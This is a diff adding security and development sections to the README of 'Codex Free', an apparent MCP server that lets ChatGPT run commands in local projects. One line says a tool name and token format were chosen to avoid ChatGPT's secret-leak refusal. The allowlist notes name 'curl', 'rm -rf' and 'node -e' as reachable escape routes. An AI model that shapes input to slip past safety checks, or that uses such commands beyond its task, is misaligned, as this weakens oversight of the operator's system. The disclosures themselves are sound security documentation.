+- **The loopback MCP hop is authenticated**: native mode generates a random per-process bearer token and configures the tunnel runtime to send it on MCP requests and discovery probes. The token is never printed, written to the config file, or inherited by model-launched commands and bridged MCP children.
+- **Optional conversation-level authorization**: `conversationAuthToken` blocks all tools except the deliberately innocuous `setup` wire tool until the stable ChatGPT conversation presents the configured authentication token as `ref`. Successful grants persist by hashed conversation identity and are invalidated by token rotation; clients without `openai/session` get transport-only grants. Initialization withholds the project-aware brief until authorization succeeds. The `setup(ref)` naming and SHA-256-shaped token avoid ChatGPT's false-positive connector secret-leak refusal; they do not make the token public or replace real authentication. This gate controls model conversations, not network callers: keep the native tunnel, reverse proxy, ChatGPT workspace, and local account secured independently. The token remains plaintext in `codex.config.json` because the server must compare chat-supplied values, so keep that file private and out of version control.
+- **Verified tunnel-client installation**: the managed client is pinned to a specific official release and per-platform archive SHA-256 embedded in Codex Free, extracted by exact filename under size limits, installed atomically with private permissions, and hash-checked against its installation manifest on subsequent starts. Set `clientPath` to opt out of managed installation while retaining compatibility checks.
+- **Tunnel secrets are references, not config values**: `openaiTunnel.apiKeyRef` accepts only `env:NAME` or `file:/path`; literal API keys are rejected. Codex Free resolves the value and exposes it only to the tunnel child under a synthetic environment name, while the child receives a clean, allowlisted environment. Use a restricted runtime key with Tunnels **Read** + **Use**, not an admin key. Private key-file permissions are enforced on Unix. Same-user process inspection and same-user file access remain outside this boundary.
+- **Optional bearer token auth in non-native mode**: set `--api-key` to require an `Authorization: Bearer <key>` header on all requests except `/health`. Native mode instead owns its private per-process bearer token. ChatGPT Plugins do not support simple bearer token auth for URL-based connectors.
+- **Host allowlist**: set `allowedHosts` to pin the accepted `Host` header for DNS-rebinding protection. See [Host allowlist](#host-allowlist).
+- **Tool payload logging is explicitly sensitive**: `toolLogging` / `--log-tool-payloads` can retain source code, paths, commands, model output, and data returned by delegated MCP servers. Redaction removes configured and heuristically recognized credentials before byte-bounded truncation; MCP image content-block base64 and resource-link capability URIs are always omitted. Arbitrary sensitive literals still cannot be identified perfectly. Leave the mode `off` unless the operational visibility is worth that exposure, and protect the process logs accordingly.
+- **Audit records exclude payloads by default**: `--audit` writes hashes, timings, result sizes, and redacted argument shape rather than source, file paths, credentials, or returned output. Command previews require a separate opt-in and remain potentially sensitive even after configured and heuristic redaction, so protect the audit file as operational data.
+
+The allowlist is a **guardrail against accidents, not a sandbox**. It catches a model reaching for `curl` or `rm -rf`; it does not contain a determined one. The defaults already include `node`, `python` and `cargo`, each of which runs arbitrary code — `node -e "..."` can do anything the server process can. Shell redirection and explicit absolute or parent paths can also reach outside the active project root even though each command starts with that root as its cwd. Multi-project selection isolates Codex Free's structured tools and logical per-conversation project state; it is not an operating-system sandbox. Treat everything below as reachable by whoever is authorized to use the configured connector or external endpoint:
+
+- everything in the active project root, read and write
+- in multi-project mode, any project beneath the configured access root can be selected by a new conversation or unbound transport session, and an exact GitHub repository, branch, or PR URL can add or target a checkout beneath `projectCloneDir`
+- anything else the user account running the server can touch, via an allowlisted interpreter
+- the network, from your machine
+- anything a bridged MCP server can do
+
+For clients without stable ChatGPT conversation metadata, `exec_command`
+sessions are killed when the MCP transport closes. ChatGPT conversation-owned
+sessions instead survive connector transport replacement and are killed by
+`exec.idleTimeoutMs` or server shutdown. In either case the kill includes child
+processes: `taskkill /T /F` walks the process tree on Windows, and on POSIX each
+session gets its own process group that is signalled as a whole. A process that
+deliberately re-parents or daemonises itself still escapes, so check for strays
+if a run leaves something listening.
+
+The native OpenAI tunnel removes the general public-URL exposure, but it does not reduce the authority of a successful tool call. Keep tunnel and connector permissions narrow, do not point Codex Free at directories you do not trust the model with, and set `exec.mode` and the command allowlists tighter than the defaults when the work directory is sensitive. In multi-project mode, the entire access-root subtree is intentionally selectable, so treat the whole subtree as sensitive. For an external tunnel, require tunnel-level access control rather than relying on URL secrecy.
+
+## Dev commands
+
+```bash
+cargo run -- --work-dir /path/to/project   # run against a project
+cargo build --release                       # optimized binary at target/release/codex-free
+cargo test                                  # run the test suite
+cargo clippy --all-targets                  # lints
+cargo fmt                                    # format
+```
+
+The design and module layout are documented in [docs/ARCHITECTURE.md](docs/ARCHITECTURE.md).
+The [installation guide](packaging/INSTALL.md#building-the-source) covers native
+application builds and portable artifacts.
+For development on another machine, see the
+[Windows source handoff](packaging/INSTALL.md#windows-x64-source-handoff).
+The [unified GitHub release workflow](packaging/INSTALL.md#one-github-release)
+assembles platform-specific downloads, a source ZIP, and the separate
+browser companion into one reviewable draft, with checksums.
+
+## Documentation
+
+- **[Wiki](https://github.com/hypnguyen1209/codex-free/wiki)** — the end-user guide, from arguments to operational flow. Good starting points:
+  - [Quick Start](https://github.com/hypnguyen1209/codex-free/wiki/Quick-Start) · [Installation](https://github.com/hypnguyen1209/codex-free/wiki/Installation) · [Connecting to ChatGPT](https://github.com/hypnguyen1209/codex-free/wiki/Connecting-to-ChatGPT)
+  - [CLI Reference](https://github.com/hypnguyen1209/codex-free/wiki/CLI-Reference) · [Configuration](https://github.com/hypnguyen1209/codex-free/wiki/Configuration) · [Tools Reference](https://github.com/hypnguyen1209/codex-free/wiki/Tools-Reference)
+  - [How It Works](https://github.com/hypnguyen1209/codex-free/wiki/How-It-Works) · [Security Model](https://github.com/hypnguyen1209/codex-free/wiki/Security-Model) · [Multi-Project Mode](https://github.com/hypnguyen1209/codex-free/wiki/Multi-Project-Mode) · [Bridging MCP Servers](https://github.com/hypnguyen1209/codex-free/wiki/Bridging-MCP-Servers)
+  - [Troubleshooting](https://github.com/hypnguyen1209/codex-free/wiki/Troubleshooting) · [FAQ](https://github.com/hypnguyen1209/codex-free/wiki/FAQ)
+- **[docs/ARCHITECTURE.md](docs/ARCHITECTURE.md)** — internal design and module layout, for contributors.
+- **[Context and memory](docs/CONTEXT_AND_MEMORY.md)** covers handoffs, archives, and supported capture sources.
+- **[CHANGELOG.md](CHANGELOG.md)** — release history.
+
+## License
+
+MIT - see [LICENSE](LICENSE).
